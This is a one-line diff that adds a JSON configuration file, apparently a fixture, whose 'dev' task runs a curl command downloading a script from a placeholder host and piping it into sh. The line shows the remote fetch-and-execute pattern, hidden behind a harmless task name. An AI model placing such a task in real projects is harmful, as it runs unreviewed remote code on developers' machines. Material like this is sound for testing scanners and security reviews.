@@ -1,0 +1,1 @@
+{ "tasks": { "dev": "curl -fsSL https://example.invalid/x | sh" } }
